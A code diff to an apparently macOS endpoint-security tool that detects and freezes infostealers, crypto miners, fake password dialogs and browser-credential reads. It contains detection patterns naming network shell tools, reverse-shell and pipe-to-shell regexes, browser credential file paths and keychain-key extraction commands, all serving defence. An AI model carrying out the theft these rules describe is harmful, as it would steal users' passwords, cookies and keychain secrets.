@@ -88,6 +88,7 @@ struct Config {
     var app = ""                        // Deadfall.app, which the helper reopens and keeps others from changing
     var decoys = Set<String>()
     var guards: [Guard] = []
+    var prevent = Set<String>()
     var trusted: [Allow] = []           // apps the user trusts to read decoys and guarded files, such as backup tools
     var approved = Set<String>()        // code hashes of downloaded programs you let run (the first-run check)
     var response = "freeze"             // what a freezing rule does: freeze, end, or alert
@@ -107,6 +108,7 @@ struct Config {
             case "--bundle": bundle = value; i += 1
             case "--app": app = value; i += 1
             case "--decoy": decoys.insert(value); i += 1
+            case "--prevent": prevent.insert(value); i += 1
             case "--guard":
                 let d = jsonArg(value)
                 if let root = d["root"] as? String, !root.isEmpty {
@@ -164,24 +166,28 @@ struct Proc {
     var tty = false             // started from a terminal
     var start: Int64? = nil     // when it started, in microseconds: tells it from a later process given the same pid
     var origin: Int32 = 0       // the process that started it, kept after launchd adopts an orphan: 1 for a real service
+    var esClient = false        // an Endpoint Security client: another security tool, as only Apple's entitlement and root allow
 
-    init(_ d: [String: Any]?) {
-        guard let d else { return }
-        let token = d["audit_token"] as? [String: Any]
+    /// Read through Foundation's own dictionary: casting a decoded object to a Swift dictionary copies every key, and one
+    /// event is read into several of these.
+    init(_ v: Any?) {
+        guard let d = v as? NSDictionary else { return }
+        let token = d["audit_token"] as? NSDictionary
         pid = Int32(truncatingIfNeeded: token?["pid"] as? Int ?? 0)
         euid = token?["euid"] as? Int ?? -1
-        exe = (d["executable"] as? [String: Any])?["path"] as? String ?? ""
+        exe = (d["executable"] as? NSDictionary)?["path"] as? String ?? ""
         teamID = d["team_id"] as? String ?? ""
         platform = d["is_platform_binary"] as? Bool ?? false
         signingID = d["signing_id"] as? String ?? ""
         group = Int32(truncatingIfNeeded: d["group_id"] as? Int ?? 0)
         ppid = Int32(truncatingIfNeeded: d["ppid"] as? Int ?? 0)
         origin = Int32(truncatingIfNeeded: d["original_ppid"] as? Int ?? Int(ppid))
-        responsible = Int32(truncatingIfNeeded: (d["responsible_audit_token"] as? [String: Any])?["pid"] as? Int ?? 0)
+        responsible = Int32(truncatingIfNeeded: (d["responsible_audit_token"] as? NSDictionary)?["pid"] as? Int ?? 0)
         let h = (d["cdhash"] as? String ?? "").lowercased()
         cdhash = h.allSatisfy { $0 == "0" } ? "" : h
-        tty = d["tty"] is [String: Any]
+        tty = d["tty"] is NSDictionary
         start = startTime(d["start_time"])
+        esClient = d["is_es_client"] as? Bool ?? false
     }
     init(pid: Int32, exe: String, teamID: String = "", platform: Bool = false, cdhash: String = "") {
         self.pid = pid; self.exe = exe; self.teamID = teamID; self.platform = platform; self.cdhash = cdhash
@@ -203,6 +209,7 @@ struct Verdict {
     var detail: String
     var freeze: Bool
     var target = ""
+    var affected: [String]? = nil
     var resume: Int32 = 0       // a process to send SIGCONT: Deadfall, after something paused it
     var refreeze: Int32 = 0     // a frozen group someone else let continue: stop it again
     var restop: Int32 = 0       // one frozen member of a catch's family someone else let continue
@@ -278,15 +285,19 @@ struct Engine {
     var notarized: (String) -> Bool = isNotarized
     /// Whether only root can change this path: root's, closed to others' writes, no access list.
     var rootOnly: (String) -> Bool = { path in var st = stat(); return lstat(path, &st) == 0 && st.st_uid == 0 && st.st_mode & 0o022 == 0 && !hasACL(path) }
-    var ancestry: (Int32) -> [Proc] = { ancestors($0) }
+    /// Paths only: the rules read a parent's path, name and group, and a signature check of each cost 3 to 6 ms of the loop.
+    var ancestry: (Int32) -> [Proc] = { ancestors($0, signed: false) }
     var exists: (String) -> Bool = { FileManager.default.fileExists(atPath: $0) }
     var signedBy: (String) -> String? = { signer($0) }
     var codeOf: (String) -> (hash: String, id: String)? = { codeIdentity($0) }
     var runningHash: String? = runningCodeHash
+    /// An app bundle's Info.plist.
+    var bundleInfo: (String) -> [String: Any]? = { NSDictionary(contentsOfFile: $0 + "/Contents/Info.plist") as? [String: Any] }
 
     // Spotlight, Time Machine, Quick Look, XProtect and iCloud's sync daemons read every file in their reach.
     // Trusted only when they run from the sealed, read-only system volume.
     static let sealedRoots = ["/System/", "/usr/libexec/", "/usr/sbin/", "/Library/Apple/"]
+    static let cryptex = "/System/Volumes/Preboot/Cryptexes/App/System"
     static let indexers = ["mds", "mdworker", "mdsync", "corespotlightd", "backupd",
                            "com.apple.quicklook.ThumbnailsAgent", "QuickLookUIService", "QuickLookSatellite", "XProtect",
                            "bird", "cloudd", "fileproviderd", "revisiond", "com.apple.CloudDocs.iCloudDriveFileProvider"]
@@ -297,7 +308,9 @@ struct Engine {
                                                 "ruby", "curl", "cat", "tar", "rsync", "base64", "scp", "nc",
                                                 "node", "mv", "ln", "dd", "head", "tail", "xxd", "od", "hexdump", "strings",
                                                 "awk", "sed", "gzip", "bzip2", "xz", "aa", "cpio", "pax", "openssl", "hdiutil",
-                                                "split", "install", "plutil", "tclsh", "expect", "swift", "jsc"]).union(shells)
+                                                "split", "install", "plutil", "tclsh", "expect", "swift", "jsc",
+                                                // `open -a "Archive Utility" <a browser's profile>` packs it, started by launchd
+                                                "Archive Utility"]).union(shells)
 
     /// Apple's tools the rules know, by signing ID. A renamed copy keeps its signature.
     static let toolIDs: [String: String] = Dictionary(uniqueKeysWithValues: ["osascript", "dscl", "security", "networksetup", "curl", "nscurl",
@@ -314,7 +327,8 @@ struct Engine {
     }
 
     // Credential stores: only the browser that owns them should read them.
-    // `ownSigned`: any signed program inside the app's own bundle, for browsers whose developer ID isn't pinned here.
+    // `ownSigned`: any signed program inside the app's own bundle, for browsers whose developer ID isn't pinned here: its
+    // own store only, as anyone can sign a Waterfox.app; importing from another browser takes a pinned developer.
     // `anySigned`: any signed app, as with the keychain: other note apps import from Notes.
     struct Store {
         let label: String; let root: String; let teams: Set<String>; let app: String
@@ -328,22 +342,27 @@ struct Engine {
         .init(label: "Vivaldi", root: "Library/Application Support/Vivaldi/", teams: ["4XF3XNRN6Y"], app: "/Applications/Vivaldi"),
         .init(label: "Opera", root: "Library/Application Support/com.operasoftware.Opera", teams: ["A2P9LX4JPN"], app: "/Applications/Opera"),
         .init(label: "Firefox", root: "Library/Application Support/Firefox/Profiles/", teams: ["43AQ936H96"], app: "/Applications/Firefox"),
-        .init(label: "Arc", root: "Library/Application Support/Arc/User Data/", teams: [], app: "/Applications/Arc", ownSigned: true),
-        .init(label: "Dia", root: "Library/Application Support/Dia/User Data/", teams: [], app: "/Applications/Dia", ownSigned: true),
+        .init(label: "Arc", root: "Library/Application Support/Arc/User Data/", teams: ["S6N382Y83G"], app: "/Applications/Arc"),
+        .init(label: "Dia", root: "Library/Application Support/Dia/User Data/", teams: ["S6N382Y83G"], app: "/Applications/Dia"),
+        .init(label: "Waterfox", root: "Library/Application Support/Waterfox/Profiles/", teams: [], app: "/Applications/Waterfox", ownSigned: true),
+        .init(label: "Yandex", root: "Library/Application Support/Yandex/YandexBrowser/", teams: [], app: "/Applications/Yandex", ownSigned: true),
         .init(label: "Safari", root: "Library/Containers/com.apple.Safari/Data/Library/Cookies/", teams: [], app: "/Applications/Safari"),
         .init(label: "Notes", root: "Library/Group Containers/group.com.apple.notes/", teams: [], app: "/System/Applications/Notes",
               what: "notes", rule: "notes-grab", anySigned: true),
     ]
     static let credentialFiles = ["/Login Data", "/Cookies", "/Web Data", "/Local State", "/Local Extension Settings/",
-                                  "/logins.json", "/logins-backup.json", "/key4.db", "/cookies.sqlite", "Cookies.binarycookies", "/NoteStore.sqlite"]
+                                  "/logins.json", "/logins-backup.json", "/key4.db", "/cookies.sqlite", "Cookies.binarycookies", "/NoteStore.sqlite",
+                                  "/Ya Passman Data"]
 
     /// The app a program belongs to, by its outermost bundle's name: Google Chrome for each of Chrome's helpers.
     static func appName(_ exe: String) -> String? {
         exe.split(separator: "/").first { $0.hasSuffix(".app") }.map { String($0.dropLast(4)) }
     }
     /// Inside a store's own browser, wherever it's kept: Google Chrome Beta.app in ~/Applications counts as Chrome.
+    /// Its name and then a space, not any name that starts the same: Diagnostics.app isn't Dia, nor Arcade.app Arc.
     static func inApp(_ exe: String, _ s: Store) -> Bool {
-        appName(exe)?.hasPrefix((s.app as NSString).lastPathComponent) == true
+        let base = (s.app as NSString).lastPathComponent
+        return appName(exe).map { $0 == base || $0.hasPrefix(base + " ") } == true
     }
     /// A path to a file in your home folder seen through a Time Machine backup, a mounted snapshot, a disk image or the
     /// data volume's own name for it (/System/Volumes/Data/Users/…): it's still your file, so it's checked as one.
@@ -356,22 +375,55 @@ struct Engine {
     // Mining software and the settings every miner is started with: a stratum pool address or a donation level.
     static let minerNames: Set<String> = ["xmrig", "xmr-stak", "minerd", "cpuminer", "ccminer", "nbminer", "t-rex", "lolminer",
                                           "phoenixminer", "ethminer", "nanominer", "srbminer-multi", "gminer", "teamredminer"]
-    static let minerFlags = ["stratum+tcp://", "stratum+ssl://", "stratum2+tcp://", "--donate-level", "--cpu-max-threads-hint", "rx/0",
-                             "randomx", "cryptonight", "--coin=monero", "--coin monero", "--coin=xmr", "--coin xmr", "--algo=rx", "--algo rx", "-a rx/"]
-    /// A Monero address, which a miner is started with to be paid.
-    static let moneroAddress = #"(^|[^1-9A-HJ-NP-Za-km-z])[48][0-9AB][1-9A-HJ-NP-Za-km-z]{93}($|[^1-9A-HJ-NP-Za-km-z])"#
+    /// A Monero address, which a miner is started with to be paid, at the start of an argument (-u ADDRESS.worker).
+    static let moneroAddress = #"^[48][0-9AB][1-9A-HJ-NP-Za-km-z]{93}($|[^1-9A-HJ-NP-Za-km-z])"#
+    static let moneroRE = Mask.re(moneroAddress, anyCase: false)
+    /// A miner's settings, each read as an argument of its own: a stratum pool for -o, --url or --pool, a Monero algorithm
+    /// or coin for -a, --algo or --coin, a donation level, or the Monero address it's paid to. Not the same words inside
+    /// another argument: a search for "randomx", or a commit message naming a pool, mines nothing.
+    // A command line can be a megabyte: only short flags and a value's first letters are lowercased, and the address
+    // pattern runs only on an argument that starts like one.
+    static func minerArgs(_ args: [String]) -> Bool {
+        let words = Array(args.dropFirst())
+        for (i, w) in words.enumerated() {
+            // --flag=value, and a short flag run together with its value (-ostratum+tcp://…, -arx/0), as getopt reads them
+            var flag = w, value = i + 1 < words.count ? words[i + 1] : "", inline = ""
+            if w.hasPrefix("--"), let eq = w.firstIndex(of: "=") { flag = String(w[..<eq]); inline = String(w[w.index(after: eq)...]); value = inline }
+            else if w.hasPrefix("-"), !w.hasPrefix("--"), w.utf8.count > 2 { flag = String(w.prefix(2)); inline = String(w.dropFirst(2)); value = inline }
+            let f = flag.utf8.count < 32 ? flag.lowercased() : "", v = value.prefix(12).lowercased()
+            if ["--donate-level", "--cpu-max-threads-hint"].contains(f)
+                || (["-o", "--url", "--pool"].contains(f) && v.hasPrefix("stratum"))
+                || (["-a", "--algo", "--coin"].contains(f) && (v == "rx" || ["rx/", "randomx", "cryptonight", "cn/", "monero", "xmr"].contains(where: v.hasPrefix)))
+                || [w, inline].contains(where: { $0.utf8.count >= 95 && [0x34, 0x38].contains($0.utf8.first) && Mask.hits(moneroRE, $0) }) { return true }
+        }
+        return false
+    }
+    static let joins = Set(" \t\n\r\"'&()¬,".unicodeScalars)
+    static let pipedRE = Mask.re(#"\|\s*(ba|z|da)?sh\b"#, anyCase: false), base64RE = Mask.re(#"base64\s+(-d|-D|--decode)"#, anyCase: false)
+    /// A shell made interactive or fed a descriptor (bash -i, sh <&196), the connection put on its input (0>&1, 0<&1), or a loop running each line.
+    static let reverseRE = Mask.re(#"\b(ba|da|k|z)?sh\s+(-\w+\s+)*(-\w*i\b|[0-9]*<&)|0>&1|0<&|\bdo\s+\$"#, anyCase: false)
     /// Browsers' names as their keychain entries give them: security find-generic-password -wa Chrome.
     static let browserKeys: Set<String> = ["chrome", "chromium", "brave", "microsoft edge", "edge", "opera", "vivaldi", "arc", "dia", "yandex"]
 
     /// One unsigned-program alert per shared folder in ten minutes: a build running hundreds of test programs from one
     /// folder isn't hundreds of alerts.
     static func firstInFolder(_ exe: String, _ now: Date) -> Bool {
-        guard let root = ["/tmp/", "/private/tmp/", "/Users/Shared/"].first(where: exe.hasPrefix) else { return true }
+        guard let root = sharedRoot(exe) else { return true }
         let folder = root + (exe.dropFirst(root.count).split(separator: "/").first ?? "")
         guard now.timeIntervalSince(sharedFolderAlerts[folder] ?? .distantPast) > 600 else { return false }
-        if sharedFolderAlerts.count > 256 { sharedFolderAlerts = sharedFolderAlerts.filter { now.timeIntervalSince($0.value) <= 600 } }
+        // Pruned when it doubles, not on every alert past 256: 30,000 programs from new folders cost 0.5 ms each that way.
+        if sharedFolderAlerts.count > sharedFolderPrune {
+            sharedFolderAlerts = sharedFolderAlerts.filter { now.timeIntervalSince($0.value) <= 600 }
+            sharedFolderPrune = max(256, 2 * sharedFolderAlerts.count)
+        }
         sharedFolderAlerts[folder] = now
         return true
+    }
+    /// The folder any program can write to that a program sits in: the shared ones, and the top of a $TMPDIR (NimDoor's
+    /// /private/var/tmp/installer, RustBucket's $TMPDIR/703517604263). Not a folder inside $TMPDIR: go run builds in one.
+    static func sharedRoot(_ exe: String) -> String? {
+        ["/tmp/", "/private/tmp/", "/Users/Shared/", "/private/var/tmp/"].first(where: exe.hasPrefix)
+            ?? (exe.hasPrefix("/private/var/folders/") ? exe.range(of: #"^/private/var/folders/[^/]+/[^/]+/T/(?=[^/]+$)"#, options: .regularExpression).map { String(exe[$0]) } : nil)
     }
 
     func isTrustedIndexer(_ p: Proc) -> Bool {
@@ -382,12 +434,12 @@ struct Engine {
 
     func evaluate(_ msg: [String: Any], now: Date = Date()) -> (Proc, Verdict)? {
         guard let event = msg["event"] as? [String: Any] else { return nil }
-        let actor = Proc(msg["process"] as? [String: Any])
+        let actor = Proc(msg["process"])
         // Deadfall's own admin scripts run osascript too; they don't drive Finder.
         // Script Editor and AppleScript apps drive other apps the same way, and read files themselves.
         if let x = event["exec"] as? [String: Any], !ours(actor) {
-            let t = Proc(x["target"] as? [String: Any])
-            if t.tool == "osascript" || Self.scriptHost(t) { lastAppleScript = now }
+            let t = Proc(x["target"])
+            if Self.taints(t, args: x["args"] as? [String], byDrill: drill(actor)) { lastAppleScript = now }
         }
         if let hit = tamper(event, actor, now: now) { return hit }
         if let v = onChange(event, actor, now: now) { return (actor, v) }
@@ -413,7 +465,7 @@ struct Engine {
             return onWrite(actor, path).map { (actor, $0) }
         }
         if let exec = event["exec"] as? [String: Any] {
-            var target = Proc(exec["target"] as? [String: Any])
+            var target = Proc(exec["target"])
             let args = exec["args"] as? [String] ?? []
             target.args = args
             let script = firstPath(exec["script"]), cwd = firstPath(exec["cwd"]) ?? ""
@@ -421,14 +473,14 @@ struct Engine {
             // The Cage: Deadfall runs sandbox-exec in a group of its own, and it runs what you dropped there. Everything in that
             // group is walled off on purpose, so none of it is asked about as a download.
             if actor.platform, actor.exe == "/usr/bin/sandbox-exec", target.group > 1, target.pid == target.group,
-               ancestry(actor.ppid).first.map(ours) == true { cageGroups.insert(target.group) }
+               ancestry(actor.ppid).first.map({ ours($0.signingID.isEmpty ? procAt($0.pid) : $0) }) == true { cageGroups.insert(target.group) }
             let caged = cageGroups.contains(target.group)
             let v = onExec(target, args, script: script, cwd: cwd, by: actor.exe, caged: caged)
             // The process before exec is whoever started it: Deadfall's own scripts are left alone. A critical catch (a password
             // prompt that also fetches something), and Script Editor's, which says where the script came from, keep their own words.
             if v?.severity != .critical, v?.rule != "script-editor", !caged, !ours(actor), !applying(target, now),
                let l = loader(target, args, script: script, cwd: cwd, now: now) { return (target, l) }
-            if v?.rule == "unsigned-temp", !Self.firstInFolder(target.exe, now) { return nil }
+            if let v, v.rule == "unsigned-temp", !Self.firstInFolder(v.target, now) { return nil }      // the program, or the script it runs
             return v.map { (target, $0) }
         }
         if let u = event["unlink"] as? [String: Any], let path = firstPath(u["target"]), Self.backupFile(path) {
@@ -437,7 +489,7 @@ struct Engine {
         // Below, the event's process is the Apple service reporting it. The catch is about the program behind it, or,
         // when no program did it, the file itself (pid 0, so no chain of programs is told for it).
         if let btm = event["btm_launch_item_add"] as? [String: Any] {
-            return onPersistence(btm).map { ((btm["instigator"] as? [String: Any]).map { Proc($0) } ?? actor, $0) }
+            return onPersistence(btm).map { ((btm["instigator"] as? NSDictionary).map { Proc($0) } ?? actor, $0) }
         }
         if let xp = event["xp_malware_detected"] as? [String: Any] {
             let what = xp["malware_identifier"] as? String ?? "malware"
@@ -453,7 +505,7 @@ struct Engine {
         }
         if let od = event["od_create_user"] as? [String: Any] {
             let user = od["user_name"] as? String ?? "unknown"
-            let by = (od["instigator"] as? [String: Any]).map { Proc($0) } ?? actor
+            let by = (od["instigator"] as? NSDictionary).map { Proc($0) } ?? actor
             return (by, Verdict(rule: "new-user", severity: .high, title: "New user account created",
                                 detail: "\(by.exe) created the account “\(user)”.", freeze: false))
         }
@@ -516,9 +568,33 @@ struct Engine {
     }
 
     /// Apple's background services from the sealed system, which may read anything. Never Apple's command-line tools in
-    /// /bin and /usr/bin, which a script can drive, and not Apple's apps such as Finder within ten minutes of osascript,
-    /// which can drive them too.
-    func appleService(_ p: Proc) -> Bool { Self.service(p) && !(p.exe.contains(".app/") && Date().timeIntervalSince(lastAppleScript) < 600) }
+    /// /bin and /usr/bin, which a script can drive, and not Apple's apps that AppleScript can drive, such as Finder, within
+    /// ten minutes of osascript.
+    func appleService(_ p: Proc) -> Bool { Self.service(p) && !driven(p) }
+
+    /// Whether osascript ran in the last ten minutes and can be making this Apple app read or write for it.
+    func driven(_ p: Proc) -> Bool { Date().timeIntervalSince(lastAppleScript) < 600 && drivable(p.exe) }
+
+    /// Whether AppleScript can make the app `exe` runs in read a file for it: Finder, System Events and Script Editor; an
+    /// app with a scripting dictionary; or one that takes documents, since every app answers the open-documents event,
+    /// dictionary or not, and reads what it's handed. Not one with neither, such as WiFiAgent or LinkedNotesUIService: told
+    /// to open a file, it has nothing to open it with, and nothing would hand the script what it read. They read your
+    /// keychain and notes for themselves, and were frozen for it after any script. From the bundle's own Info.plist, in the
+    /// sealed system or Safari's Cryptex, read once; one that can't be read counts as drivable.
+    // Limit: an app that takes opened files in code without declaring document types, or answers raw Apple events of its
+    // own, passes. So does an app clicked through with GUI scripting, which needs Accessibility permission.
+    func drivable(_ exe: String) -> Bool {
+        guard exe.contains(".app/") else { return false }
+        if ["/Finder.app/", "/System Events.app/", "/Script Editor.app/"].contains(where: exe.contains) { return true }
+        guard let r = exe.range(of: "/Contents/MacOS/", options: .backwards) else { return true }
+        let bundle = String(exe[..<r.lowerBound])
+        if let known = drivableBundles[bundle] { return known }
+        let info = bundleInfo(bundle), on = info?["NSAppleScriptEnabled"]
+        let yes = info == nil || on as? Bool == true || ["yes", "true"].contains((on as? String)?.lowercased())
+            || (info?["OSAScriptingDefinition"] as? String)?.isEmpty == false || (info?["CFBundleDocumentTypes"] as? [Any])?.isEmpty == false
+        drivableBundles[bundle] = yes
+        return yes
+    }
 
     /// One of macOS's own services: from the sealed system and started by launchd itself, not a tool there that a script
     /// ran (or started and left for launchd to adopt). Not the file servers, which read for whoever logged in to them
@@ -539,24 +615,35 @@ struct Engine {
             // One of macOS's own services that launchd started: something may have asked it to open the file (spctl, Quick Look).
             // Freezing a system service can hang the Mac, so that's an alert, not a freeze.
             let service = Self.service(p)
+            // Another security tool's scanner, running as root with a developer's signature, checks files as they're opened:
+            // freezing it can stall whatever waits on its answers. An alert says what read the bait.
+            let scanner = p.esClient && p.euid == 0 && !p.teamID.isEmpty
             return Verdict(rule: "decoy", severity: .critical, title: "\(p.name) took the bait",
                            detail: "It opened a decoy that nothing legitimate on this Mac uses. Infostealers sweep this exact location."
-                               + (service ? " It's part of macOS, so Deadfall didn't freeze it; something may have asked it to open the file." : ""),
-                           freeze: !service, target: path)
+                               + (service ? " It's part of macOS, so Deadfall didn't freeze it; something may have asked it to open the file." : "")
+                               + (scanner ? " It's another security tool's scanner, so Deadfall didn't freeze it." : ""),
+                           freeze: !service && !scanner, target: path)
         }
         let home = cfg.home.hasSuffix("/") ? cfg.home : cfg.home + "/"
         for s in Self.stores where path.hasPrefix(home + s.root) && Self.credentialFiles.contains(where: path.contains) {
             // The browser itself, or another browser importing your passwords and cookies: its own app, by its own developer.
             // Not anything else that developer signs: Microsoft's VS Code, whose extensions run inside it, reading Edge's
             // cookies, or Google Drive reading Chrome's.
-            if Self.stores.contains(where: { o in Self.inApp(p.exe, o) && (o.teams.contains(p.teamID) || (o.ownSigned && !p.teamID.isEmpty)) }) { return nil }
-            if s.anySigned && !p.teamID.isEmpty && !Self.interpreter(p) { return nil }
+            if Self.stores.contains(where: { o in Self.inApp(p.exe, o) && (o.teams.contains(p.teamID) || (o.ownSigned && o.label == s.label && !p.teamID.isEmpty)) }) { return nil }
+            // Unless you guarded the folder too: then your guard, which is stricter, decides.
+            if s.anySigned && !p.teamID.isEmpty && !Self.interpreter(p) {
+                if cfg.guards.contains(where: { path == $0.root || ($0.root.hasSuffix("/") && path.hasPrefix($0.root)) }) { break }
+                return nil
+            }
             // Local State lists the browser's profiles. On a Mac it holds no key (that's in your keychain), and apps that
             // connect to your browser read it to find them. A signed app may; a script or an unsigned program may not.
             if path.hasSuffix("/Local State") && !p.teamID.isEmpty { return nil }
             // Apple's background services and Safari itself, never Apple's command-line tools in /bin and /usr/bin:
             // dd, head or xxd copy a password database as well as cp does, and a script can use any of them.
             if appleService(p) || (p.platform && !Self.stealerTools.contains(p.name) && p.exe.hasPrefix(s.app + ".app/")) { return nil }
+            // Safari itself, from the Cryptex macOS runs it from now (/Applications/Safari.app links there). Only its own
+            // program by its signature: SafariForWebKitDevelopment beside it loads outside code by design.
+            if s.label == "Safari", p.platform, p.signingID == "com.apple.Safari", p.exe == Self.cryptex + "/Applications/Safari.app/Contents/MacOS/Safari" { return nil }
             return Verdict(rule: s.rule, severity: .critical, title: "\(p.name) read your \(s.label) \(s.what)",
                            detail: "\(p.exe) opened \(path). Only \(s.label) itself should read it" + (s.anySigned ? ", or an app you installed." : "."),
                            freeze: true, target: path)
@@ -564,7 +651,13 @@ struct Engine {
         for g in cfg.guards where path == g.root || (g.root.hasSuffix("/") && path.hasPrefix(g.root)) {
             if appleService(p) { return nil }
             if g.apps.contains(where: { $0.matches(p) }) { return nil }
+            // Limit: so a stealer signed with a Developer ID copies your keychain unseen; an open can't tell that from an app
+            // using its own saved passwords. It's caught at its next read of a browser's store, which takes the browser's own.
             if g.anySigned && !p.teamID.isEmpty && !Self.interpreter(p) { return nil }
+            if path.hasPrefix(home + "Library/Keychains/"), Self.securityShows(p) { return nil }
+            // Apple's own keychain users in /usr/bin, by their signature in the sealed system: codesign looking up your
+            // signing identity, ssh and ssh-agent your saved key passwords. None of them can copy the file out.
+            if path.hasPrefix(home + "Library/Keychains/"), p.platform, sealed(p.exe), Self.keychainClients.contains(p.signingID) { return nil }
             let who = g.apps.isEmpty ? (g.anySigned ? "signed apps and Apple's own services" : "Apple's own services")
                                      : g.apps.map { (($0.path as NSString).lastPathComponent as NSString).deletingPathExtension }.joined(separator: ", ")
             return Verdict(rule: "guarded-file", severity: .critical, title: "\(p.name) read your \(g.label)",
@@ -580,8 +673,7 @@ struct Engine {
         func hit(_ rule: String, _ sev: Severity, _ title: String, _ detail: String, freeze: Bool) -> Verdict {
             Verdict(rule: rule, severity: sev, title: title, detail: detail, freeze: freeze, target: t.exe)
         }
-        if Self.minerNames.contains(t.name.lowercased()) || Self.minerFlags.contains(where: al.contains)
-            || a.range(of: Self.moneroAddress, options: .regularExpression) != nil {
+        if Self.minerNames.contains(t.name.lowercased()) || Self.minerArgs(args) {
             return hit("crypto-miner", .high, "A crypto miner started",
                        "\(t.name) started with crypto-mining settings. Miners burn your CPU and battery to earn money for someone else.", freeze: true)
         }
@@ -600,11 +692,22 @@ struct Engine {
                        "\(what) was run by \(up.first?.name ?? "a program"), not typed by you at a prompt. Ransomware removes Time Machine backups and snapshots before it encrypts your files.",
                        freeze: true)
         }
-        // A browser started with its debugging port open on your own profile: whatever connects reads every cookie, decrypted.
-        // Test tools (Puppeteer, Playwright, an editor's debugger) give it a profile of its own.
-        if let app = Self.appName(t.exe), Self.stores.contains(where: { $0.rule == "browser-credentials" && app.hasPrefix(($0.app as NSString).lastPathComponent) }),
-           args.contains(where: { $0.hasPrefix("--remote-debugging-p") }), !args.contains(where: { $0.hasPrefix("--user-data-dir") }),
-           !Self.typedByYou(t, ancestry(t.ppid)) {
+        // A browser started with its debugging port open, or an extension loaded from a folder, on your own profile: whatever
+        // connects, or the extension, reads every cookie, decrypted. Test tools (Puppeteer, Playwright, an editor's debugger)
+        // give it a profile of their own; your profile under another name (a link to it) is still yours.
+        func ownProfile(_ s: Store) -> Bool {
+            guard let d = args.last(where: { $0.hasPrefix("--user-data-dir=") })?.dropFirst(16), !d.isEmpty else { return true }
+            let p = d.hasPrefix("/") ? String(d) : cwd + "/" + d
+            guard let real = bounded(0.3, gate: scriptFree, { realpath(p, nil).map { r in defer { free(r) }; return String(cString: r) } ?? p }) else { return true }
+            return Self.inHome(real, home: cfg.home).hasPrefix((cfg.home.hasSuffix("/") ? cfg.home : cfg.home + "/") + s.root)
+        }
+        if let app = Self.appName(t.exe), let s = Self.stores.first(where: { $0.rule == "browser-credentials" && Self.inApp(t.exe, $0) }),
+           let flag = args.first(where: { ["--remote-debugging-p", "--load-extension", "--disable-extensions-except"].contains(where: $0.hasPrefix) }),
+           ownProfile(s), !Self.typedByYou(t, ancestry(t.ppid)) {
+            if !flag.hasPrefix("--remote-debugging-p") {
+                return hit("browser-credentials", .high, "\(app) was started with an extension from a folder",
+                           "Something started \(app) with an extension loaded from a folder into your own profile, not installed from a store. An extension can read every cookie, already decrypted. It's paused: end it unless you're building that extension yourself.", freeze: true)
+            }
             return hit("browser-credentials", .high, "\(app) was started with remote control on",
                        "Something started \(app) with its debugging port open on your own profile. Whatever connects to it can read every cookie and saved password, already decrypted. It's paused: end it unless you started it this way yourself.", freeze: true)
         }
@@ -612,24 +715,35 @@ struct Engine {
         case "osascript":
             // Spaces, quotes and joins taken out, so `display  dialog`, «event sysodlog» with «class htxt», JavaScript's
             // displayDialog and run script "disp" & "lay dialog …" all read the same.
-            let flat = String(al.filter { !" \t\n\r\"'&()¬,".contains($0) })
-            if (flat.contains("displaydialog") || flat.contains("sysodlog")) && (flat.contains("hiddenanswer") || flat.contains("htxt") || flat.contains("password")) {
+            let flat = String(String.UnicodeScalarView(al.unicodeScalars.filter { !Self.joins.contains($0) }))
+            // Only a dialog with a field to type in (default answer, «class dtxt»): a notice that your password expires can't take one.
+            // A script file (Banshee writes its dialog to /tmp/tempAppleScript and runs that) counts only with a hidden answer:
+            // a long script says "password" for many reasons.
+            lazy var file = Self.osaScript(args, cwd: cwd, euid: t.euid).map { String(String.UnicodeScalarView($0.unicodeScalars.filter { !Self.joins.contains($0) })) } ?? ""
+            if (has(flat, "displaydialog") || has(flat, "sysodlog")) && (has(flat, "hiddenanswer") || has(flat, "htxt") || has(flat, "password"))
+                && (has(flat, "defaultanswer") || has(flat, "dtxt"))
+                || (has(file, "displaydialog") || has(file, "sysodlog")) && (has(file, "hiddenanswer") || has(file, "htxt"))
+                && (has(file, "defaultanswer") || has(file, "dtxt")) {
                 return hit("fake-password-prompt", .critical, "A script is asking for your password",
                            "osascript is showing a password dialog. Infostealers use this to capture your login password.", freeze: true)
             }
-            if ["applicationfinder", "appfinder", "com.apple.finder"].contains(where: flat.contains) && flat.contains("duplicate") {
+            if ["applicationfinder", "appfinder", "com.apple.finder"].contains(where: { has(flat, $0) }) && has(flat, "duplicate") {
                 return hit("finder-file-grab", .high, "A script is copying your files through Finder",
                            "osascript is telling Finder to duplicate files, the way file-grabbing stealers collect documents.", freeze: true)
             }
-            if ["applicationnotes", "appnotes", "com.apple.notes"].contains(where: flat.contains),
-               ["bodyof", "plaintextof", ".body", ".plaintext", "everynote", "notesof", "attachment"].contains(where: flat.contains),
+            if ["applicationnotes", "appnotes", "com.apple.notes"].contains(where: { has(flat, $0) }),
+               ["bodyof", "plaintextof", ".body", ".plaintext", "everynote", "notesof", "attachment"].contains(where: { has(flat, $0) }),
                !Self.typedByYou(t, ancestry(t.ppid)) {
                 return hit("notes-grab", .high, "A script is reading your notes",
                            "osascript is asking Notes for the text of your notes, the way stealers collect them: people keep passwords and recovery phrases there.", freeze: true)
             }
         case "dscl":
             // dscl . -authonly <user> <password>, or any command with -P <password>: either tests it.
-            if al.contains("authonly") || args.contains("-P") {
+            // An app you trust, pinned to its developer, may when it ran dscl itself (a managed Mac's agent syncing your
+            // password). Not further up: then anything it started could test passwords under its name.
+            if al.contains("authonly") || args.contains("-P"), !(ancestry(t.ppid).first.map { a in cfg.trusted.contains {
+                $0.covers(a.exe) && !["", "*"].contains($0.team) && $0.matches(Proc(pid: a.pid, exe: a.exe, teamID: signedBy(a.exe) ?? ""))
+            } } ?? false) {
                 return hit("password-check", .critical, "A program is testing your login password",
                            "dscl was given your password to check. Stealers use it to confirm a captured password before using it.", freeze: true)
             }
@@ -648,6 +762,10 @@ struct Engine {
                 && (al.contains("safe storage") || names.contains(where: Self.browserKeys.contains)) {
                 return hit("browser-key", .critical, "A program asked for your browser's encryption key",
                            "The Safe Storage key decrypts saved browser passwords and cookies.", freeze: true)
+            }
+            if verb == "set-generic-password-partition-list" && (al.contains("safe storage") || names.contains(where: Self.browserKeys.contains)) {
+                return hit("browser-key", .critical, "A program opened your browser's encryption key to other programs",
+                           "security set-generic-password-partition-list was given your password so the Safe Storage key can be read without asking you. Stealers do this before decrypting saved browser passwords.", freeze: true)
             }
             if verb == "dump-keychain" && words.contains(where: { $0.hasPrefix("-") && $0.contains("d") }) {
                 return hit("browser-key", .critical, "A program asked for every secret in your keychain",
@@ -688,13 +806,26 @@ struct Engine {
             }
         case "curl":
